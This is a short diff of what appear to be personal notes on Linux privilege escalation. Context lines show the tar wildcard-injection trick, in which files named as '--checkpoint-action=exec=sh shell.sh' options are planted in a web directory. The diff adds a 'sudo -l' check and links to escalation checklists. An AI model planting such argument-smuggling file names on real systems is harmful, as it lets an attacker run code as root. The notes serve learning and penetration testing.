@@ -12,6 +12,9 @@ touch "/var/www/html/--checkpoint-action=exec=sh shell.sh"
 touch "/var/www/html/--checkpoint=1"
 ```
 
+# Find files could run as root
+`sudo -l`
+
 # Expand knowledge
 * https://github.com/netbiosX/Checklists/blob/master/Linux-Privilege-Escalation.md
 * https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Linux%20-%20Privilege%20Escalation.md
